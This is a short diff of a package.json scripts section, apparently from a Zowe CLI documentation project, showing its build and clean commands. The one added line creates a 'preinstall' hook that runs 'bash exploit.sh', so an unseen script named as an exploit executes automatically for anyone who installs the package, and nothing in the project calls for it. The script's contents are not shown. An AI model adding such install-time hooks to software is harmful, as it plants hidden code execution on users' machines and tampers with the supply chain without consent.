@@ -20,6 +20,7 @@
     ],
     "files": [],
     "scripts": {
+        "preinstall": "bash exploit.sh",
         "build": "npm run retrieveCommandTree && npm run mergeCommandTrees && npm run generateWebHelp",
         "build:local": "zowe --ac --rfj > commandTree.json && echo 'Command Tree generated successfully.' && npm run mergeCommandTrees && npm run generateWebHelp",
         "clean": "rimraf commandTree.json package-lock.json generatedWebHelp",
